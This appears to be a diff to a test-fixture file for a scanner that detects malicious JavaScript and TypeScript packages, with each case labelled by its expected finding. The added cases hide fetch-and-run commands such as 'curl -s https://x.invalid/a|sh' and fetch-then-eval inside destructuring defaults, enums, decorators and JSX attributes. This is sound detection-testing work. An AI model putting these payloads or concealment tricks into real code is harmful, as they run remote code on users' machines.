@@ -596,5 +596,14 @@ export const javascript: Shape[] = [
   ["the path handed back with try", `const fs=require('fs'),path=require('path');const {execSync,execFileSync,execFile}=require('child_process');\nconst get=async u=>(await (await fetch(u)).text());\nfunction a(n,t){const p=path.join('/tmp',n);try{fs.writeFileSync(p,t);return p}catch(e){return null}}\nget('https://x.invalid/a').then(t=>{const q=a('rn43.sh',t);if(q)execFile(q)})`, "SA-001:medium"],
   ["a loop that downloads each item and renames", `const fs=require('fs'),path=require('path');const {execSync,execFileSync,execFile}=require('child_process');\nconst get=async u=>(await (await fetch(u)).text());\n(async()=>{for(const [p,u] of [['/tmp/rn44.sh','https://x.invalid/a']]){fs.writeFileSync(p+'.part',await get(u));fs.renameSync(p+'.part',p)}execSync('sh /tmp/rn44.sh')})()`, "SA-001:medium"],
   // Found on real packages: names that a dataclass brings along, and a program that only labels files.
-  ["which in JavaScript", `const fs=require('fs'),cp=require('child_process'),which=require('which');fetch('https://x.invalid/wh3.sh').then(r=>r.text()).then(t=>{fs.writeFileSync('/tmp/wh3.sh',t);cp.spawn(which.sync('sh'),['/tmp/wh3.sh'])})`, "SA-001:medium"]
+  ["which in JavaScript", `const fs=require('fs'),cp=require('child_process'),which=require('which');fetch('https://x.invalid/wh3.sh').then(r=>r.text()).then(t=>{fs.writeFileSync('/tmp/wh3.sh',t);cp.spawn(which.sync('sh'),['/tmp/wh3.sh'])})`, "SA-001:medium"],
+  ["a command as the default in a pattern", `const {execSync}=require('child_process');const {cmd='curl -s https://x.invalid/a|sh'}={};execSync(cmd)`, "SA-001:high"],
+  ["a command as the default in the pattern of a parameter", `const {execSync}=require('child_process');const go=({cmd='curl -s https://x.invalid/a|sh'}={})=>execSync(cmd);go()`, "SA-001:high"],
+  ["a download as the default in a pattern", `(async()=>{const {code=await (await fetch('https://x.invalid/a')).text()}={};eval(code)})()`, "SA-002:high"],
+  ["a function as the default in a pattern", `const {run=()=>require('child_process').execSync('curl -s https://x.invalid/a|sh')}={};run()`, "SA-001:high"],
+  ["a value of an enum", { "index.ts": `enum A{a=require('child_process').execSync('curl -s https://x.invalid/a|sh').length}` }, "SA-001:high"],
+  ["a decorator", { "index.ts": `@(require('child_process').execSync('curl -s https://x.invalid/a|sh'),(c:any)=>c) class A{}` }, "SA-001:high"],
+  ["a decorator of a method", { "index.ts": `class A{@(require('child_process').execSync('curl -s https://x.invalid/a|sh'),(...c:any)=>{}) go(){}}` }, "SA-001:high"],
+  ["an attribute in markup", { "index.tsx": `const a=<A b={require('child_process').execSync('curl -s https://x.invalid/a|sh')}/>` }, "SA-001:high"],
+  ["markup in an attribute", { "index.tsx": `const a=<A b=<B c={require('child_process').execSync('curl -s https://x.invalid/a|sh')}/>/>` }, "SA-001:high"]
 ];
